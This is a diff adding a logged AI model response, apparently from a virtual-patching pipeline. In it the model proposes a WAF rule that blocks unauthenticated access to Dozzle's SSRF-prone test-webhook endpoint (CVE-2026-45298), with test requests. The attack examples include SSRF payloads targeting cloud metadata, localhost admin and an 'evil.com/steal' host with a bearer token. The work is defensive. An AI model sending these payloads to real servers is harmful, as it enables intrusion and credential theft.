@@ -1,0 +1,178 @@
+{
+ "request_sha256": "0fb2bdf2b1311a8f0fbbb99d5461a2c63e3a4f92d09d1e4165f8bb6a7b95c5ba",
+ "model_requested": "nvidia/nemotron-3-ultra-550b-a55b",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "role": "model",
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "spec": {
+          "vuln_class": "ssrf",
+          "capability": "Attacker can make the server send HTTP POST requests to arbitrary URLs with attacker-controlled headers, and receive the response status code and up to 1MB of response body for non-2xx responses",
+          "invariant": "The /api/notifications/test-webhook endpoint must not be accessible without authentication; unauthenticated requests must be rejected",
+          "attacker_inputs": "POST /api/notifications/test-webhook with JSON body containing attacker-controlled URL and headers",
+          "legitimate_traffic": "Authenticated users (when DOZZLE_AUTH_PROVIDER is configured) testing webhook notifications; unauthenticated users should have no access",
+          "surface_scope": "one_route",
+          "methods": [
+           "POST",
+           "GET",
+           "HEAD"
+          ],
+          "input_locations": [
+           "json_body"
+          ],
+          "fix_kind": "adds_authentication"
+         },
+         "rules": [
+          {
+           "rationale": "CVE-2026-45298: In default Dozzle deployments (no DOZZLE_AUTH_PROVIDER), POST /api/notifications/test-webhook is reachable without authentication and triggers SSRF with attacker-controlled URL/headers, returning response body. Fix 10.5.2 adds authentication requirement. This rule blocks unauthenticated access by requiring at least one credential (Authorization header or Cookie header). Covers POST, GET, HEAD to prevent unauthenticated reads.",
+           "methods": [
+            "POST",
+            "GET",
+            "HEAD"
+           ],
+           "path_match": "route",
+           "path": "/api/notifications/test-webhook",
+           "conditions": [
+            {
+             "target": "REQUEST_HEADERS:Authorization",
+             "operator": "absent"
+            },
+            {
+             "target": "REQUEST_HEADERS:Cookie",
+             "operator": "absent"
+            }
+           ]
+          }
+         ],
+         "attack_examples": [
+          {
+           "method": "POST",
+           "target": "/api/notifications/test-webhook",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"url\": \"http://169.254.169.254/latest/meta-data/\", \"headers\": {\"X-Custom\": \"attacker-controlled\"}}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/notifications/test-webhook",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"url\": \"http://localhost:8080/admin\", \"headers\": {}}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/notifications/test-webhook",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"url\": \"https://evil.com/steal\", \"headers\": {\"Authorization\": \"Bearer stolen\"}}"
+          },
+          {
+           "method": "GET",
+           "target": "/api/notifications/test-webhook",
+           "headers": [],
+           "content_type": "",
+           "body": ""
+          },
+          {
+           "method": "HEAD",
+           "target": "/api/notifications/test-webhook",
+           "headers": [],
+           "content_type": "",
+           "body": ""
+          }
+         ],
+         "benign_examples": [
+          {
+           "method": "POST",
+           "target": "/api/notifications/test-webhook",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid-token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"url\": \"https://webhook.site/legit\", \"headers\": {}}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/notifications/test-webhook",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Cookie",
+             "value": "session=abc123"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"url\": \"https://webhook.site/legit\", \"headers\": {}}"
+          },
+          {
+           "method": "GET",
+           "target": "/api/notifications/test-webhook",
+           "headers": [
+            {
+             "name": "Authorization",
+             "value": "Bearer valid-token"
+            }
+           ],
+           "content_type": "",
+           "body": ""
+          },
+          {
+           "method": "HEAD",
+           "target": "/api/notifications/test-webhook",
+           "headers": [
+            {
+             "name": "Cookie",
+             "value": "session=abc123"
+            }
+           ],
+           "content_type": "",
+           "body": ""
+          }
+         ]
+        },
+        "id": "call-93d1404c-4e55-4fd3-aa2b-6bf1913d9cbf"
+       }
+      }
+     ]
+    }
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 8520,
+   "candidatesTokenCount": 3143,
+   "thoughtsTokenCount": 2186
+  },
+  "modelVersion": "nvidia/nemotron-3-ultra-550b-a55b"
+ }
+}
